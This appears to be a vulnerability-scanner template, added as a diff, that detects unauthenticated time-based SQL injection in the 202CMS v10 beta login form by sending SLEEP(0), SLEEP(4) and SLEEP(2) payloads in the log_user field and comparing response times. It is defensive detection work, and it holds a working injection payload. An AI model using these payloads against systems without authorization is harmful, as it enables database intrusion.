@@ -1,0 +1,144 @@
+# Reproduced on the 202CMS 1.0 beta sources (inc/login.php) with MariaDB 11; the SLEEP form also delays on MySQL 8.0.
+# htmlspecialchars() leaves single quotes unescaped before PHP 8.1. A random user name matches no row: no login, no UPDATE.
+uid: 16797535-af6d-4403-b820-02a2378c9977
+name: "202CMS v10 beta unauthenticated SQL injection through the login form (CVE-2019-25538, CVE-2019-25539)"
+description: "202CMS v10 beta inserts the log_user value of its login form into a SQL query. The test confirms the application from its footer, then submits the form with a user name that asks the database to sleep for 0, 4 and 2 seconds, and reports the site only when the response times follow those delays. The user names used match no account, so nobody is logged in and nothing is written."
+category: sqli
+cves: [CVE-2019-25538, CVE-2019-25539]
+cvss: 8.2
+severity: high
+tags: [202cms, sqli, intrusive]
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2019-25538"
+  - "https://nvd.nist.gov/vuln/detail/CVE-2019-25539"
+  - "https://www.exploit-db.com/exploits/46579"
+confidence_base: 0.30
+services: [http, https]
+author: noctis
+version: "1.0.0"
+
+steps:
+  - id: init-page
+    action: set_var
+    var_name: page
+    var_value: {status: 0, body: ""}
+
+  - id: init-base
+    action: set_var
+    var_name: base
+    var_value: "none"
+
+  - id: identify-page
+    action: http_request
+    method: GET
+    path: "{{dir}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 15
+    condition: 'base == "none"'
+    store_as: page
+    loop:
+      var: dir
+      over: ["", "/202cms", "/cms", "/202cms10beta"]
+
+  - id: identify
+    action: script
+    condition: 'base == "none"'
+    store_as: base
+    code: |
+      let b = if type_of(page.body) == "string" { page.body } else { "" };
+      if page.status == 200 && stridx(b, "Powered by 202CMS") >= 0 { dir } else { "none" }
+
+  - id: payloads
+    action: script
+    condition: 'base != "none"'
+    store_as: q
+    loop:
+      var: once
+      count: 1
+    code: |
+      let n = rand_int(100000, 899999);
+      let out = [];
+      for s in [0, 4, 2] {
+        n += 1;
+        out.push(url_encode("noctis" + n + "' AND (SELECT 1 FROM (SELECT SLEEP(" + s + ")) AS x" + n + ")#"));
+      }
+      #{ zero: out[0], four: out[1], two: out[2] }
+
+  - id: init-t0
+    action: set_var
+    var_name: t0
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-t4
+    action: set_var
+    var_name: t4
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: init-t2
+    action: set_var
+    var_name: t2
+    var_value: {status: 0, duration_ms: 0}
+
+  - id: t-zero
+    action: http_request
+    method: POST
+    path: "{{base}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 30
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "log_user={{q.zero}}&log_pass=noctis&btn_login=Login"
+    condition: 'base != "none"'
+    store_as: t0
+
+  - id: t-four
+    action: http_request
+    method: POST
+    path: "{{base}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 30
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "log_user={{q.four}}&log_pass=noctis&btn_login=Login"
+    condition: 't0.status == 200'
+    store_as: t4
+
+  - id: t-two
+    action: http_request
+    method: POST
+    path: "{{base}}/index.php"
+    port: "{{port}}"
+    tls_insecure: true
+    timeout_secs: 30
+    headers:
+      Content-Type: "application/x-www-form-urlencoded"
+    body: "log_user={{q.two}}&log_pass=noctis&btn_login=Login"
+    condition: 't0.status == 200 && t4.duration_ms >= t0.duration_ms + 3500'
+    store_as: t2
+
+  - id: timing
+    action: script
+    store_as: hit
+    code: |
+      if t0.status == 200 && t4.status == 200 && t2.status == 200
+         && t4.duration_ms >= t0.duration_ms + 3500
+         && t2.duration_ms >= t0.duration_ms + 1500
+         && t4.duration_ms >= t2.duration_ms + 1200 {
+        "response time follows the injected SLEEP"
+      } else { "" }
+
+  - id: sql-injection
+    action: match
+    source: hit
+    pattern: 'injected SLEEP'
+    on_match:
+      finding:
+        title: "202CMS: unauthenticated SQL injection in the login form"
+        description: "The log_user value is executed as SQL: SLEEP(0), SLEEP(4) and SLEEP(2) subqueries delayed the responses accordingly. An unauthenticated visitor can read the database."
+        remediation: "202CMS is unmaintained: take it offline, or change the login query to a prepared statement."
+        confidence_delta: 0.65
+        qod: 97
+        evidence: "{{hit}} (SLEEP 0, 4 and 2 at {{base}}/index.php)"
